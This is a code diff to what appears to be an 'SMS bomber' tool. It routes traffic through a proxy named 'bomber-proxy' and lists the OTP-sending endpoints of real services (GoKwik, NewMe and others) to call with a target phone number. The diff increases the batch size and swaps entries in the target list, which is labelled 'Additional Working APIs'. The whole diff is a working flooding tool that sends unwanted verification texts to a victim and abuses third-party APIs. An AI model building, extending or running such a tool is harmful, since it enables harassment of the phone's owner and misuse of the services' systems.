@@ -8,7 +8,7 @@ const CORS = {
   "Access-Control-Allow-Headers": "Content-Type",
 };
 
-const BATCH_SIZE = 2;
+const BATCH_SIZE = 3;
 const BATCH_DELAY_MS = 1;
 
 const PROXY_BASE = "https://bomber-proxy.thestudyspark.workers.dev";
@@ -19,8 +19,7 @@ function targets(num) {
   const F = { "Content-Type": "application/json" };
   const a = (name, type, url, method, headers, body) => ({ name, type, url, method, headers, body });
 
-  return [
-    a("Yesofficerapi","SMS",`https://yesofficerapi.cloudflare.net.in/get/sendotp?phone=${n}`,"GET",{"accept":"*/*","accept-language":"en-US,en;q=0.9","source":"website"}),
+  return [ 
 a("GoKwik SMS","SMS","https://gkx.gokwik.co/v3/gkstrict/auth/otp/send","POST",{"Content-Type":"application/json"},J({"phone":n,"country":"in"})),
 a("NewMe SMS","SMS","https://prodapi.newme.asia/web/otp/request","POST",{"Content-Type":"application/json"},J({"mobile_number":n,"resend_otp_request":true})),
 // === Additional Working APIs ===
